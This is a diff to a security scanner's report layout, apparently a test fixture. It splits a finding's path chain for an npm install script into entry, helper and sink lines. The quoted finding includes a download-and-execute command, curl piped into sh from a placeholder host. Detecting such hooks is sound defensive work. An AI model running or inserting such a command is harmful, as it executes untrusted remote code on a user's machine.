@@ -28,7 +28,10 @@ DANGER                                   1 critical · 3 high · 2 info
   HIGH      RC-AUTO-090   package.json:3                        confidence high
             npm install script runs on install and reaches download-and-execute
             (RC-DLX-001) after 3 steps: package.json -> x.js -> x.sh
-            Path chain-1: package.json:3 -> x.js -> x.sh:2
+            Path chain-1
+                    entry  package.json:3
+                 -> helper x.js
+                 -> sink   x.sh:2
             > curl -s https://example.invalid/x | sh
             Why  Because tools run this automatically.
             Do   Read it first.
